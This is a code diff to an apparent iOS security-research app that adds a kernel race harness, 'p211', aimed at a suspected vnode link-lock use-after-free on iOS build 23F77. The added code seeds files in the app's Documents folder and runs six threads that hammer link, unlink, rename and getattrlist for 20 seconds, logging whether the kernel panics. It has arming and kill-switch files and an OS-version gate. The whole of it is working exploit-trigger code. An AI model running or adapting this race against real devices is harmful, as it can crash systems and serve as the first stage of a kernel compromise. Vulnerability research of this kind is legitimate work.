@@ -37,6 +37,7 @@
 #import <stdlib.h>
 #import <string.h>
 #import <sys/event.h>
+#import <sys/attr.h>
 #import <sys/stat.h>
 #import <sys/syscall.h>
 #import <unistd.h>
@@ -220,6 +221,41 @@ static int p205h_count_sdata(int kqfd, uint64_t target) {
     int hits = 0;
     for (int i = 0; i < n; i++) if (sd[i] == target) hits++;
     return hits;
+}
+
+
+/* p211 — vnode link-lock UAF candidate on 23F77: "vnode_link_lock_suspended" fix string absent on disk. */
+static volatile int g_p211_stop = 0;
+static volatile uint64_t g_p211_ops = 0;
+static char g_p211_cdir[512] = {0};
+
+static void p211_getattr(const char *path) {
+    struct attrlist al; memset(&al, 0, sizeof al);
+    al.bitmapcount = ATTR_BIT_MAP_COUNT;
+    al.commonattr = ATTR_CMN_NAME | ATTR_CMN_OBJTYPE | ATTR_CMN_FILEID;
+    char buf[512];
+    (void)getattrlist(path, &al, buf, sizeof buf, 0);
+}
+
+static void *p211_racer_thread(void *arg) {
+    long tid = (long)arg;
+    unsigned int seed = (unsigned int)(0x9e3779b9u * (unsigned)(tid + 3) ^ (unsigned)time(NULL));
+    char a[512], b[512], c[512];
+    while (!g_p211_stop) {
+        int i = (int)(rand_r(&seed) % 256);
+        int j = (i + 1 + (int)(rand_r(&seed) % 255)) % 256;
+        snprintf(a, sizeof a, "%s/f%03d", g_p211_cdir, i);
+        snprintf(b, sizeof b, "%s/f%03d", g_p211_cdir, j);
+        snprintf(c, sizeof c, "%s/h%03ld_%03d", g_p211_cdir, (long)(tid % 16), i);
+        (void)link(a, c);
+        (void)unlink(c);
+        (void)rename(a, b);
+        (void)link(b, c);
+        p211_getattr(a);
+        (void)unlink(c);
+        __sync_fetch_and_add(&g_p211_ops, 1);
+    }
+    return NULL;
 }
 
 @implementation P205AioReclaimAlias
@@ -735,6 +771,105 @@ static void p205h_start_hold(void) {
     p205h_start_hold();
     if (lfd >= 0) { close(lfd); g_p205_lfd = -1; }
     return [NSString stringWithFormat:@"p205h v7: reclaimed=%d survivedPuts=%d remUnreclaimedHeld=%d — pull log before force-quit.", nReclaimed, survivedPuts, remUnmatched];
+}
+
+
++ (NSString *)tapVnodeLink {
+    static BOOL s_p211_ran = NO;
+    if (s_p211_ran) return @"p211: already ran this process — force-quit to reset (log preserved).";
+    s_p211_ran = YES;
+
+    NSString *docs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject ?: @"/tmp";
+    NSString *lp = [docs stringByAppendingPathComponent:@"p211_vnode_log.txt"];
+    int lfd = open(lp.fileSystemRepresentation, O_CREAT | O_TRUNC | O_WRONLY, 0644);
+    g_p205_lfd = lfd;
+    int dirfd = open(docs.fileSystemRepresentation, O_RDONLY);
+    if (dirfd >= 0) { fsync(dirfd); close(dirfd); }
+
+    NSString *osver = [LabDeviceProfile osversion] ?: @"?";
+    NSFileManager *fm = [NSFileManager defaultManager];
+    BOOL killSw = [fm fileExistsAtPath:[docs stringByAppendingPathComponent:@"p211_noarm.txt"]];
+    BOOL arm = !killSw && [fm fileExistsAtPath:[docs stringByAppendingPathComponent:@"p211_arm.txt"]];
+
+    p205_log([NSString stringWithFormat:@"=== p211 session %@ BUILD p211-vnode-linklock-v1 ===", LabLocalMilitaryNow() ?: @"?"]);
+    p205_log([NSString stringWithFormat:@"machine %@ os %@ killSw=%d arm=%d hasKread=NO (vnode link-lock candidate 132409/132439 — fix marker absent on 23F77)", [LabDeviceProfile machine] ?: @"?", osver, (int)killSw, (int)arm]);
+
+    NSString *subdir = [docs stringByAppendingPathComponent:@"p211_vl"];
+    [fm createDirectoryAtPath:subdir withIntermediateDirectories:YES attributes:nil error:nil];
+    strlcpy(g_p211_cdir, subdir.fileSystemRepresentation, sizeof g_p211_cdir);
+
+    for (NSString *fn in [fm contentsOfDirectoryAtPath:subdir error:nil] ?: @[]) {
+        [fm removeItemAtPath:[subdir stringByAppendingPathComponent:fn] error:nil];
+    }
+
+    int mkOk = 0, linkOk = 0, linkEperm = 0, firstLinkErr = 0;
+    for (int i = 0; i < 32; i++) {
+        char p[512]; snprintf(p, sizeof p, "%s/f%03d", g_p211_cdir, i);
+        int fd = open(p, O_CREAT | O_RDWR | O_TRUNC, 0600);
+        if (fd >= 0) { (void)write(fd, "x", 1); close(fd); mkOk++; }
+    }
+    for (int i = 0; i < 32; i++) {
+        char a[512], b[512];
+        snprintf(a, sizeof a, "%s/f%03d", g_p211_cdir, i);
+        snprintf(b, sizeof b, "%s/t%03d", g_p211_cdir, i);
+        if (link(a, b) == 0) linkOk++;
+        else { int e = errno; if (!firstLinkErr) firstLinkErr = e; if (e == EPERM || e == EACCES) linkEperm++; }
+    }
+    p211_getattr(g_p211_cdir);
+    p205_log([NSString stringWithFormat:@"[S0] files=%d linkOk=%d linkEPERM=%d firstLinkErr=%d (%s)", mkOk, linkOk, linkEperm, firstLinkErr, strerror(firstLinkErr)]);
+
+    for (int i = 0; i < 32; i++) { char b[512]; snprintf(b, sizeof b, "%s/t%03d", g_p211_cdir, i); unlink(b); }
+    for (int i = 0; i < 32; i++) { char p[512]; snprintf(p, sizeof p, "%s/f%03d", g_p211_cdir, i); unlink(p); }
+
+    if (!arm || killSw || linkOk == 0 || linkEperm > 0) {
+        p205_log(linkOk == 0
+                 ? @"[S0] VERDICT: link(2) denied in app container -> vnode link-lock unreachable here. Clean close."
+                 : @"[S0] link(2) reachable in own Documents. Unarmed stop (create p211_arm.txt + force-quit for armed 20s race on 23F77).");
+        close(lfd); g_p205_lfd = -1;
+        return linkOk == 0 ? @"p211: link() denied by sandbox (clean stop)" : @"p211 unarmed OK — create p211_arm.txt + force-quit to arm 23F77 race";
+    }
+
+    if (![osver isEqualToString:@"23F77"]) {
+        p205_log([NSString stringWithFormat:@"[gate] osversion=%@ != 23F77 — race skipped on non-target SKU.", osver]);
+        close(lfd); g_p205_lfd = -1;
+        return @"p211: non-23F77 SKU — race skipped safely";
+    }
+
+    for (int i = 0; i < 256; i++) {
+        char p[512]; snprintf(p, sizeof p, "%s/f%03d", g_p211_cdir, i);
+        int fd = open(p, O_CREAT | O_RDWR | O_TRUNC, 0600);
+        if (fd >= 0) { (void)write(fd, "v", 1); close(fd); }
+    }
+    p205_log(@"[ARM] 256 own files seeded — starting 6 racer threads for 20s window (PANIC-POSSIBLE; pull .ips after panic).");
+
+    enum { NTH = 6 };
+    pthread_t ths[NTH];
+    for (long i = 0; i < NTH; i++) { ths[i] = NULL; pthread_create(&ths[i], NULL, p211_racer_thread, (void *)i); }
+
+    uint64_t startMs = (uint64_t)([[NSDate date] timeIntervalSince1970] * 1000.0);
+    int hb = 0;
+    while ((uint64_t)([[NSDate date] timeIntervalSince1970] * 1000.0) - startMs < 20000) {
+        if ([fm fileExistsAtPath:[docs stringByAppendingPathComponent:@"p211_stop.txt"]]) {
+            p205_log(@"[stop] p211_stop.txt seen — stopping cleanly.");
+            break;
+        }
+        for (int i = 0; i < 256; i++) {
+            char p[512]; snprintf(p, sizeof p, "%s/f%03d", g_p211_cdir, i);
+            struct stat st;
+            if (stat(p, &st) != 0) {
+                int fd = open(p, O_CREAT | O_RDWR, 0600);
+                if (fd >= 0) close(fd);
+            }
+        }
+        usleep(500000);
+        hb++;
+        p205_log([NSString stringWithFormat:@"[hb %d] t~%dms ops=%llu running...", hb, hb * 500, (unsigned long long)g_p211_ops]);
+    }
+    g_p211_stop = 1;
+    for (int i = 0; i < NTH; i++) if (ths[i]) pthread_join(ths[i], NULL);
+    p205_log([NSString stringWithFormat:@"[DONE] SURVIVED vnode link-lock window (ops=%llu, no kernel panic). hasKread=NO.", (unsigned long long)g_p211_ops]);
+    close(lfd); g_p205_lfd = -1;
+    return [NSString stringWithFormat:@"p211: SURVIVED race window (ops=%llu, no panic). Log p211_vnode_log.txt.", (unsigned long long)g_p211_ops];
 }
 
 @end
